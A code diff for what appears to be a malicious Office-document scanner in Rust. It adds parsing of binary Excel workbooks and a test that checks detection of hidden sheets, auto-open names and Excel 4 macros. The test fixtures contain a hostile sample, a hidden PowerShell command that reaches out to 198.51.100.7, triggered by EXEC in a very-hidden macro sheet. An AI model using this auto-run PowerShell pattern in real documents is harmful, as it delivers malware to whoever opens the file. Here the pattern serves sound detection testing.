@@ -283,6 +283,9 @@ fn description(names: &[String], types: &str) -> String {
     };
     let lower = types.to_ascii_lowercase();
     let mut said = Vec::new();
+    if names.iter().any(|name| name == "xl/workbook.bin") {
+        said.push("binary");
+    }
     if lower.contains("macroenabled") {
         said.push("macro-enabled");
     }
@@ -338,9 +341,11 @@ pub fn examine_inside(data: &[u8], depth: usize) -> DocumentFeatures {
             || lower.ends_with("oleobject.bin")
             || lower.contains("/activex/") && ending == "bin";
         let is_markup = matches!(ending, "xml" | "rels" | "vml");
+        let is_records = !is_embedded && !is_macros && crate::xlsb::is_part(&lower);
         if !is_markup
             && !is_embedded
             && !is_macros
+            && !is_records
             && !matches!(
                 ending,
                 "rtf" | "htm" | "html" | "mht" | "exe" | "dll" | "js" | "vbs" | "hta"
@@ -377,6 +382,8 @@ pub fn examine_inside(data: &[u8], depth: usize) -> DocumentFeatures {
                 }
             }
             features.embed(name, &bytes);
+        } else if is_records {
+            crate::xlsb::part(&mut features, name, &bytes);
         } else if is_markup {
             let xml = String::from_utf8_lossy(&bytes);
             if name == "[Content_Types].xml" {
@@ -785,6 +792,40 @@ mod tests {
             features.indicators[1].evidence,
             ["xl/macrosheets/sheet1.xml A1: EXEC(\"cmd /c calc\")"]
         );
+    }
+
+    #[test]
+    fn binary_workbooks_are_read() {
+        use crate::xlsb::samples::{formula_cell, name, sheet, text_token};
+        let mut workbook = sheet("Sheet1", 0, 1);
+        workbook.extend(sheet("Macro1", 2, 2));
+        workbook.extend(name("_xlnm.Auto_Open"));
+        let mut tokens = text_token("powershell -w hidden http://198.51.100.7/a");
+        tokens.extend([0x42, 1, 110, 0]);
+        let features = examine(&excel(&[
+            ("xl/workbook.bin", &workbook),
+            ("xl/macrosheets/sheet1.bin", &formula_cell(0, 0, &tokens)),
+            ("xl/printerSettings/printerSettings1.bin", &workbook),
+        ]));
+        assert_eq!(
+            features.description,
+            "Excel workbook (Office Open XML, binary)"
+        );
+        assert_eq!(
+            ids(&features),
+            [
+                "hidden_sheet",
+                "auto_start_name",
+                "excel4_macros",
+                "xlm_runs_program"
+            ]
+        );
+        assert_eq!(features.indicators[0].evidence, ["Macro1 (veryHidden)"]);
+        assert_eq!(
+            features.indicators[3].evidence,
+            ["xl/macrosheets/sheet1.bin A1: EXEC with \"powershell -w hidden http://198.51.100.7/a\""]
+        );
+        assert!(features.text.contains("http://198.51.100.7/a"));
     }
 
     #[test]
